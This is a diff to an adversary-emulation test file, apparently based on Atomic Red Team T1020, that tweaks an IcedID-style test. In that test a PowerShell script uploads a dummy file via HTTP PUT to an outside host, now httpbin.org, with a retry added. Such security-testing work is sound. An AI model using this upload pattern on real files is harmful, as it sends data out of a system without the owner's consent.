@@ -34,8 +34,8 @@ tests:
         type: url
         default: ''
     dependencies:
-      - check: if ("#{ftp_server}" -and $env:SIMTEST_FTP_USER -and $env:SIMTEST_FTP_PASSWORD) { exit 0 } else { exit
-          1 }
+      - check: if ("#{ftp_server}" -and $env:SIMTEST_FTP_USER -and $env:SIMTEST_FTP_PASSWORD) { exit 0 } else {
+          exit 1 }
         shell: powershell
         description: ftp_server is set and SIMTEST_FTP_USER and SIMTEST_FTP_PASSWORD hold the account
     execute:
@@ -64,7 +64,6 @@ tests:
     references:
       - https://attack.mitre.org/techniques/T1020/
       - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1020/T1020.yaml
-
   - id: b5bfcdf0-944f-46d8-80fc-edb0c12315fd
     name: File uploaded with HTTP PUT (IcedID style)
     description: Writes a small file and uploads it with an HTTP PUT request, as IcedID exfiltrates data.
@@ -72,8 +71,9 @@ tests:
       type: art
       art_guid: 9c780d3d-3a14-4278-8ee5-faaeb2ccfbe0
       art_name: IcedID Botnet HTTP PUT
-      changes: The file goes to a private temp folder instead of C:\temp; success checks the server answered the PUT
-        (any HTTP status; the default, google.com, refuses it); cleanup is verified.
+      changes: The file goes to a private temp folder instead of C:\temp; the default endpoint is httpbin.org, which
+        accepts PUT (ART's google.com refuses it and sometimes drops the connection instead of answering); a dropped
+        connection is retried once; success checks the server answered the PUT (any HTTP status); cleanup is verified.
     platforms:
       - windows
     privilege: user
@@ -88,15 +88,18 @@ tests:
       domain:
         description: URL to PUT the file to.
         type: url
-        default: https://google.com
+        default: https://httpbin.org/put
     execute:
       shell: powershell
       command: |
         New-Item -ItemType Directory -Force -Path "$env:TEMP\simtest-T1020" | Out-Null
         $f = "$env:TEMP\simtest-T1020\T1020_exfilFile.txt"
         Set-Content -Path $f -Value "SimTest IcedID Botnet Exfil Test"
-        try { $r = Invoke-WebRequest -Uri "#{domain}" -Method Put -ContentType "application/octet-stream" -InFile $f -UseBasicParsing -ErrorAction Stop; $code = [int]$r.StatusCode }
-        catch { if ($_.Exception.Response) { $code = [int]$_.Exception.Response.StatusCode } else { Write-Error "no answer: $($_.Exception.Message)"; exit 1 } }
+        $code = $null
+        for ($i = 1; $i -le 2 -and $null -eq $code; $i++) {
+          try { $r = Invoke-WebRequest -Uri "#{domain}" -Method Put -ContentType "application/octet-stream" -InFile $f -UseBasicParsing -ErrorAction Stop; $code = [int]$r.StatusCode }
+          catch { if ($_.Exception.Response) { $code = [int]$_.Exception.Response.StatusCode } elseif ($i -eq 2) { Write-Error "no answer: $($_.Exception.Message)"; exit 1 } else { Start-Sleep -Seconds 5 } }
+        }
         Write-Output "server answered the PUT with HTTP $code"
         exit 0
     success_criteria: The server answers the PUT.
